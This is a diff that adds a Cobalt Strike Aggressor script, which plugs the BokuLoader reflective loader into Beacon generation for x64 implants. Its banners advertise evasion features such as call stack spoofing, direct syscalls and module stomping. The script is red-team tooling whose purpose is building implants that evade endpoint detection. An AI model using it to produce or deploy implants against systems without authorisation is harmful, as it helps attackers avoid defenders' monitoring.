@@ -1,0 +1,121 @@
+#
+# BokuLoader - UDRL Compliant Aggressor Script
+# Version: 2.0 (UDRL Compliant)
+# 
+# This script integrates the UDRL-compliant BokuLoader with Cobalt Strike
+#
+
+println("[BokuLoader] Loading UDRL-compliant BokuLoader...");
+
+# Set UDRL size to 100K to support BokuLoader
+set BEACON_RDLL_SIZE {
+    println("[BokuLoader] Setting RDLL size to 100K");
+    return 100;  # 100KB reflective loader support
+}
+
+# Generate beacon with BokuLoader UDRL
+set BEACON_RDLL_GENERATE {
+    local('$barch $outputPath $loaderPath $loaderData $extractedLoader');
+    
+    $barch = $1;  # Architecture: x64 or x86
+    
+    println("[BokuLoader] BEACON_RDLL_GENERATE hook called for architecture: $barch");
+    
+    if ($barch eq "x64") {
+        # Path to BokuLoader object file
+        $loaderPath = script_resource("build/dist/BokuLoader.x64.o");
+        
+        if (!-exists $loaderPath) {
+            println("[BokuLoader] ERROR: BokuLoader.x64.o not found at: $loaderPath");
+            println("[BokuLoader] Please run 'make' in the BokuLoader directory");
+            return "";
+        }
+        
+        # Read the object file
+        $loaderData = readb($loaderPath);
+        
+        if (strlen($loaderData) == 0) {
+            println("[BokuLoader] ERROR: Failed to read BokuLoader.x64.o");
+            return "";
+        }
+        
+        println("[BokuLoader] Read object file: " . strlen($loaderData) . " bytes");
+        
+        # Extract the reflective loader code from the object file
+        $extractedLoader = extract_reflective_loader($loaderData);
+        
+        if (strlen($extractedLoader) == 0) {
+            println("[BokuLoader] ERROR: Failed to extract loader from object file");
+            return "";
+        }
+        
+        println("[BokuLoader] Successfully extracted x64 loader: " . strlen($extractedLoader) . " bytes");
+        println("[BokuLoader] Loader features:");
+        println("[BokuLoader]   - Call stack spoofing");
+        println("[BokuLoader]   - IAT hooking (13 hooks)");
+        println("[BokuLoader]   - Direct syscalls (HellsGate/HalosGate)");
+        println("[BokuLoader]   - Multiple allocators (VirtualAlloc/Heap/MapViewOfFile/ModuleStomp)");
+        println("[BokuLoader]   - Import name stomping");
+        println("[BokuLoader]   - Header zeroing (NOHEADERCOPY)");
+        
+        return $extractedLoader;
+    }
+    else if ($barch eq "x86") {
+        println("[BokuLoader] WARNING: x86 architecture not supported by BokuLoader");
+        println("[BokuLoader] Using default Cobalt Strike reflective loader for x86");
+        return "";
+    }
+    else {
+        println("[BokuLoader] ERROR: Unknown architecture: $barch");
+        return "";
+    }
+}
+
+# Optional: Generate local beacon (for testing)
+set BEACON_RDLL_GENERATE_LOCAL {
+    local('$barch $outputPath $loaderPath $loaderData $extractedLoader');
+    
+    $barch = $1;
+    
+    println("[BokuLoader] BEACON_RDLL_GENERATE_LOCAL hook called for architecture: $barch");
+    
+    if ($barch eq "x64") {
+        $loaderPath = script_resource("build/dist/BokuLoader.x64.o");
+        
+        if (!-exists $loaderPath) {
+            println("[BokuLoader] ERROR: BokuLoader.x64.o not found at: $loaderPath");
+            return "";
+        }
+        
+        $loaderData = readb($loaderPath);
+        $extractedLoader = extract_reflective_loader($loaderData);
+        
+        println("[BokuLoader] Successfully extracted x64 loader for local beacon: " . strlen($extractedLoader) . " bytes");
+        
+        return $extractedLoader;
+    }
+    else {
+        println("[BokuLoader] WARNING: x86 not supported, using default loader");
+        return "";
+    }
+}
+
+println("[BokuLoader] UDRL integration complete");
+println("[BokuLoader] ");
+println("[BokuLoader] ╔══════════════════════════════════════════════════════════════╗");
+println("[BokuLoader] ║  BokuLoader v2.0 - UDRL Compliant                            ║");
+println("[BokuLoader] ╠══════════════════════════════════════════════════════════════╣");
+println("[BokuLoader] ║  Features:                                                   ║");
+println("[BokuLoader] ║  ✓ Call Stack Spoofing                                       ║");
+println("[BokuLoader] ║  ✓ IAT Hooking (WinINet, Sleep)                             ║");
+println("[BokuLoader] ║  ✓ Direct Syscalls (HellsGate/HalosGate)                    ║");
+println("[BokuLoader] ║  ✓ Multiple Allocators (4 methods)                          ║");
+println("[BokuLoader] ║  ✓ Import Stomping & Header Zeroing                         ║");
+println("[BokuLoader] ║                                                              ║");
+println("[BokuLoader] ║  Architecture: x64 only                                      ║");
+println("[BokuLoader] ║  RDLL Size: 100KB                                            ║");
+println("[BokuLoader] ╚══════════════════════════════════════════════════════════════╝");
+println("[BokuLoader] ");
+println("[BokuLoader] Ready to generate beacons with BokuLoader!");
+println("[BokuLoader] Generate any x64 beacon to see BokuLoader in action.");
+
